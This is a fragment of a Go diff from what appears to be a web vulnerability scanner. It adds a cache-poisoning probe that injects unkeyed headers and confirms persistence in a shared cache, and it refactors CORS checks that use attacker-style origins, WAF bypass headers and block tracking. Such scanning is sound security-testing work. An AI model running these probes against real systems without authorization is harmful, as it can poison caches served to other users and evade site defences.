+		{"cache_poison_x_orig_url", "X-Original-URL", poisonPath, "url"},
+		{"cache_poison_x_rewrite_url", "X-Rewrite-URL", poisonPath, "url"},
+	}
+	for _, rawSeed := range append(append([]string(nil), spec.CustomPayloads...), spec.HintPayloads...) {
+		if k, v, ok := strings.Cut(rawSeed, ":"); ok {
+			hk := strings.TrimSpace(k)
+			hv := strings.TrimSpace(v)
+			if hk != "" && hv != "" {
+				cases = append([]cpCase{{name: "cache_poison_custom", hdr: hk, val: hv, kind: "host"}}, cases...)
+			}
+		}
+	}
+
+	cleanSpec := deriveSpec(spec, func(s *TargetSpec) {
+		s.Method = http.MethodGet
+		s.ParamIn = "header"
+	})
+	baseCBURL := *uBase
+	bq := baseCBURL.Query()
+	bq.Set("artex_cb", token+"_base")
+	baseCBURL.RawQuery = bq.Encode()
+	baseSt, baseBody, baseHdr, _, baseErr := doSpecProbe(ctx, &noRedir, baseCBURL.String(), "", "", cleanSpec)
+	if baseErr != nil {
+		return finalizeResultTelemetry(joinProbes("cache_poisoning", token, probes, "基线请求失败: "+baseErr.Error()), spec, false, false, 0)
+	}
+
+	wafBlocked := false
+	rateLimited := false
+	var retryAfterMs int64
+	trackProbeTelemetry(baseSt, baseHdr, &wafBlocked, &rateLimited, &retryAfterMs)
+
+	for i, tc := range cases {
+		if ctx != nil && ctx.Err() != nil {
+			break
+		}
+		// Fresh untouched cache-buster per probe so the baseline request does not pre-warm the cache key.
+		cbURL := *uBase
+		q := cbURL.Query()
+		q.Set("artex_cb", fmt.Sprintf("%s_%d", token, i))
+		cbURL.RawQuery = q.Encode()
+		cbStr := cbURL.String()
+
+		pSpec := deriveSpec(cleanSpec, func(s *TargetSpec) {
+			if s.Headers == nil {
+				s.Headers = map[string]string{}
+			}
+			setHeaderCI(s.Headers, tc.hdr, tc.val)
+		})
+		pSt, pBody, pHdr, _, pErr := doSpecProbe(ctx, &noRedir, cbStr, "", "", pSpec)
+		if pErr != nil {
+			continue
+		}
+		trackProbeTelemetry(pSt, pHdr, &wafBlocked, &rateLimited, &retryAfterMs)
+
+		checkEffect := func(st int, body string, hdr http.Header) bool {
+			loc := ""
+			if hdr != nil {
+				loc = hdr.Get("Location")
+			}
+			baseLoc := ""
+			if baseHdr != nil {
+				baseLoc = baseHdr.Get("Location")
+			}
+			switch tc.kind {
+			case "host":
+				return (strings.Contains(body, tc.val) && !strings.Contains(baseBody, tc.val)) ||
+					(strings.Contains(loc, tc.val) && !strings.Contains(baseLoc, tc.val))
+			case "scheme":
+				if st >= 300 && st < 400 && baseSt < 300 && strings.HasPrefix(strings.ToLower(loc), "http://") {
+					return true
+				}
+				return strings.Contains(body, "http://"+uBase.Host) && !strings.Contains(baseBody, "http://"+uBase.Host)
+			case "url":
+				if st != baseSt {
+					return true
+				}
+				return len(body) != len(baseBody) && (strings.Contains(body, poisonPath) || len(strings.TrimSpace(body)) > 0 && body != baseBody && len(body)+32 <= len(baseBody) || len(body) >= len(baseBody)+32)
+			}
+			return false
+		}
+
+		poisoned := checkEffect(pSt, pBody, pHdr)
+		persisted := false
+		cacheNote := ""
+		if poisoned {
+			// Mandatory clean follow-up request on the exact same cache-buster URL without the poison header
+			fSt, fBody, fHdr, _, fErr := doSpecProbe(ctx, &noRedir, cbStr, "", "", cleanSpec)
+			if fErr == nil {
+				trackProbeTelemetry(fSt, fHdr, &wafBlocked, &rateLimited, &retryAfterMs)
+				persisted = checkEffect(fSt, fBody, fHdr)
+				if fHdr != nil {
+					for _, ch := range []string{"X-Cache", "CF-Cache-Status", "X-Proxy-Cache", "Age"} {
+						if cv := strings.TrimSpace(fHdr.Get(ch)); cv != "" {
+							cacheNote += ch + "=" + cv + " "
+						}
+					}
+				}
+			}
+		}
+		probes = append(probes, ProbeResult{
+			Name:     tc.name,
+			Injected: tc.hdr + ": " + tc.val,
+			Hit:      persisted,
+			Detail: verdictText(persisted,
+				fmt.Sprintf("缓存投毒命中：%s 污染效果在无头干净复测请求中持久化 (%s)", tc.hdr, strings.TrimSpace(cacheNote)),
+				verdictText(poisoned, "头部仅单次反射未写入共享缓存（干净复测已恢复）", "未触发非键控头部影响"),
+			),
+		})
+		if persisted {
+			return finalizeResultTelemetry(joinProbes("cache_poisoning", token, probes, "cache poisoning verified via clean cache-hit persistence check"), spec, wafBlocked, rateLimited, retryAfterMs)
+		}
+	}
+	return finalizeResultTelemetry(joinProbes("cache_poisoning", token, probes, ""), spec, wafBlocked, rateLimited, retryAfterMs)
 }
 
 // RunCORS verifies arbitrary Origin reflection and null-origin trust combined with Access-Control-Allow-Credentials: true.
@@ -935,10 +1218,10 @@ func RunCORS(ctx context.Context, client *http.Client, targetURL, param, token s
 	spec := firstSpec(opts)
 	var probes []ProbeResult
 	evilOrigin := "https://evil-" + token + ".example.invalid"
-	uParsed, _ := http.NewRequestWithContext(ctx, http.MethodGet, targetURL, nil)
+	uParsed, _ := url.Parse(targetURL)
 	subOrigin := "https://sub.example.invalid"
-	if uParsed != nil && uParsed.URL != nil && uParsed.URL.Hostname() != "" {
-		subOrigin = "https://artex." + uParsed.URL.Hostname()
+	if uParsed != nil && uParsed.Hostname() != "" {
+		subOrigin = "https://artex." + uParsed.Hostname()
 	}
 
 	origins := []struct {
@@ -951,24 +1234,19 @@ func RunCORS(ctx context.Context, client *http.Client, targetURL, param, token s
 	}
 	wafBlocked := false
 	rateLimited := false
+	var retryAfterMs int64
 	for _, tc := range origins {
-		s := spec
-		if s.Headers == nil {
-			s.Headers = map[string]string{}
+		if ctx != nil && ctx.Err() != nil {
+			break
 		}
-		hdrCopy := make(map[string]string, len(s.Headers)+1)
-		for k, v := range s.Headers {
-			hdrCopy[k] = v
-		}
-		hdrCopy["Origin"] = tc.origin
-		s.Headers = hdrCopy
+		s := deriveSpec(spec, func(stSpec *TargetSpec) {
+			if stSpec.Headers == nil {
+				stSpec.Headers = map[string]string{}
+			}
+			setHeaderCI(stSpec.Headers, "Origin", tc.origin)
+		})
 		st, _, hdr, _, err := doSpecProbe(ctx, client, targetURL, "", "", s)
-		if st == http.StatusTooManyRequests {
-			rateLimited = true
-		}
-		if st != 0 && isWAFBlockStatus(st) {
-			wafBlocked = true
-		}
+		trackProbeTelemetry(st, hdr, &wafBlocked, &rateLimited, &retryAfterMs)
 		if err != nil || hdr == nil {
 			continue
 		}
@@ -982,17 +1260,15 @@ func RunCORS(ctx context.Context, client *http.Client, targetURL, param, token s
 			Detail:   verdictText(hit, fmt.Sprintf("Access-Control-Allow-Origin=%q 且 Allow-Credentials=true，存在跨域凭据窃取", acao), fmt.Sprintf("CORS 安全（ACAO=%q ACAC=%v）", acao, acac)),
 		})
 		if hit {
-			return finalizeResultFlags(joinProbes("cors", token, probes, "CORS credentialed origin reflection confirmed"), wafBlocked, rateLimited)
+			return finalizeResultTelemetry(joinProbes("cors", token, probes, "CORS credentialed origin reflection confirmed"), spec, wafBlocked, rateLimited, retryAfterMs)
 		}
 	}
-	if uParsed != nil && uParsed.URL != nil && uParsed.URL.Hostname() != "" {
-		suffixOrigin := "https://" + uParsed.URL.Hostname() + ".evil-" + token + ".example.invalid"
+	if uParsed != nil && uParsed.Hostname() != "" {
+		suffixOrigin := "https://" + uParsed.Hostname() + ".evil-" + token + ".example.invalid"
 		s := withBypassHeaders(spec, map[string]string{"Origin": suffixOrigin})
 		st, _, hdr, _, err := doSpecProbe(ctx, client, targetURL, "", "", s)
 		if err == nil && hdr != nil {
-			if st == http.StatusTooManyRequests {
-				rateLimited = true
-			}
+			trackProbeTelemetry(st, hdr, &wafBlocked, &rateLimited, &retryAfterMs)
 			acao := strings.TrimSpace(hdr.Get("Access-Control-Allow-Origin"))
 			acac := strings.EqualFold(strings.TrimSpace(hdr.Get("Access-Control-Allow-Credentials")), "true")
 			hit := strings.EqualFold(acao, suffixOrigin) && acac
@@ -1001,9 +1277,9 @@ func RunCORS(ctx context.Context, client *http.Client, targetURL, param, token s
 				Detail: verdictText(hit, "域名后缀信任 Bypass 触发凭据级 CORS", "CORS 后缀变体安全"),
 			})
 			if hit {
-				return finalizeResultFlags(joinProbes("cors", token, probes, "CORS suffix origin reflection confirmed"), wafBlocked, rateLimited)
+				return finalizeResultTelemetry(joinProbes("cors", token, probes, "CORS suffix origin reflection confirmed"), spec, wafBlocked, rateLimited, retryAfterMs)
 			}
 		}
 	}
-	return finalizeResultFlags(joinProbes("cors", token, probes, ""), wafBlocked, rateLimited)
+	return finalizeResultTelemetry(joinProbes("cors", token, probes, ""), spec, wafBlocked, rateLimited, retryAfterMs)
 }
